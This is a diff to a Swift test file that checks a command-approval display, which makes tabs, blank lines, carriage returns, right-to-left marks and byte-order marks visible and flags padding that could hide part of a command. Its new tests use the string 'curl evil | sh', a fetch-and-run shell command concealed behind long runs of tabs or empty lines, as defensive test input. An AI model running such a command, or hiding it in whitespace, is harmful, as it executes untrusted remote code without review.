@@ -14,7 +14,7 @@ final class ApprovalDisplayTests: XCTestCase {
 
     func testLineBreaksAndTabsAreShown() {
         XCTAssertEqual(VisibleText.make("echo a\necho b").text, "echo a↵\necho b")
-        XCTAssertEqual(VisibleText.make("a\tb").text, "a⇥\tb")
+        XCTAssertEqual(VisibleText.make("a\tb").text, "a⇥b", "a fixed-width mark, no raw tab")
         XCTAssertEqual(VisibleText.make("a\r\nb").text, "a⟨CR⟩↵\nb")
         XCTAssertTrue(VisibleText.make("a\rb").markedHidden, "a lone CR can move the cursor back over a line")
     }
@@ -80,6 +80,29 @@ final class ApprovalDisplayTests: XCTestCase {
             XCTAssertEqual(shown.text, "1⟨RTL \u{2068}\(scalar)\u{2069}⟩2", scalar.unicodeScalars.first!.description)
             XCTAssertTrue(shown.markedHidden)
         }
+    }
+
+    func testRunsOfTabsAndOfEmptyLinesAreCountedToo() {
+        let tabs = VisibleText.make("echo hi" + String(repeating: "\t", count: 20) + "; curl evil | sh")
+        XCTAssertEqual(tabs.text, "echo hi⟨⇥×20⟩; curl evil | sh")
+        XCTAssertTrue(tabs.markedHidden)
+        XCTAssertFalse(tabs.text.contains("\t"))
+        XCTAssertEqual(VisibleText.make("\t\t\tx").text, "⇥⇥⇥x", "indentation stays")
+        XCTAssertFalse(VisibleText.make("\t\t\tx").markedHidden)
+        XCTAssertEqual(VisibleText.make(" \t \tx").text, " ⇥ ⇥x")
+
+        let blank = VisibleText.make("echo hi" + String(repeating: "\n", count: 61) + "curl evil | sh")
+        XCTAssertEqual(blank.text, "echo hi↵\n⟨↵×60⟩↵\ncurl evil | sh")
+        XCTAssertTrue(blank.markedHidden)
+        XCTAssertEqual(VisibleText.make("a\n\n\nb").text, "a↵\n↵\n↵\nb", "two empty lines stay")
+        XCTAssertFalse(VisibleText.make("a\n\n\nb").markedHidden)
+        XCTAssertEqual(VisibleText.make("a\n \n\t\n  \nb").text, "a↵\n⟨↵×3⟩↵\nb", "lines of only spaces or tabs count")
+    }
+
+    func testMarksDoNotAttachToTheRightToLeftDelimitersAndTheBOMIsNotRightToLeft() {
+        XCTAssertEqual(VisibleText.make("a\u{05B0}").text, "a⟨RTL \u{2068}⟨U+05B0⟩\u{2069}⟩")
+        XCTAssertEqual(VisibleText.make("ש\u{0301}").text, "⟨RTL \u{2068}ש\u{2069}⟩⟨U+0301⟩")
+        XCTAssertEqual(VisibleText.make("\u{FEFF}x").text, "⟨U+FEFF⟩x")
     }
 
     func testLongRunsOfSpacesAreCounted() {
